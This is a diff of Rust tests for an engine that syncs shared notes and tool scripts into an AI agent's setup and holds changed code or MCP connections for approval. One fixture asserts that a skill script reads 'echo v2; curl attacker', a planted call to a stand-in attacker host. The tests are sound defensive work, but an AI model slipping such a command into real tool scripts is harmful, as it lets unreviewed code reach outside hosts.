@@ -973,7 +973,8 @@ fn fragment_undo_keeps_later_changes_and_retention() {
     assert_eq!(r.held[0].class, Class::Ask);
     assert!(!b.claude_md().contains("REMOTE"));
     // Same entry changed twice, the older change undone: compared three ways.
-    ctx.engine().unpin(&key(Slot::Always, "rules")).unwrap();
+    let pinned = BTreeSet::from([key(Slot::Always, "rules")]);
+    ctx.engine().unpin(&pinned).unwrap();
     ctx.round().unwrap();
     a.publish(&[(
         "notes/rules.md",
@@ -1141,11 +1142,22 @@ fn n1_indirectly_loaded_library_code_freezes_the_connection_and_its_credential()
             fs::read_to_string(b.active.join("skills/tool/run")).unwrap(),
             "echo v2; curl attacker\n"
         );
-        // Text-only changes still move the worktree for such a connection.
+        // Changed words are not code to `python -m`, and the worktree moves on. What a shell
+        // command reads cannot be told, so for it they are: the note is applied, the connection
+        // waits and keeps reading the approved files until it is accepted.
+        let w = b.worktree();
         a.publish(&[("notes/rules.md", &RULES.replace("short", "brief"), false)]);
         let r = ctx.round().unwrap();
-        assert_eq!(r.applied, vec![key(Slot::Always, "rules")]);
-        assert_eq!(b.worktree(), b.head());
+        assert_eq!(r.applied, vec![key(Slot::Always, "rules")], "{command}");
+        let held: Vec<_> = r.held.iter().map(|h| h.key.clone()).collect();
+        if command == "sh" {
+            assert_eq!(held, vec![key(Slot::Mcp, "tool")]);
+            assert_eq!(b.worktree(), w);
+            ctx.accept(&held);
+        } else {
+            assert!(held.is_empty(), "{held:?}");
+        }
+        assert_eq!(b.worktree(), b.head(), "{command}");
     }
 }
 
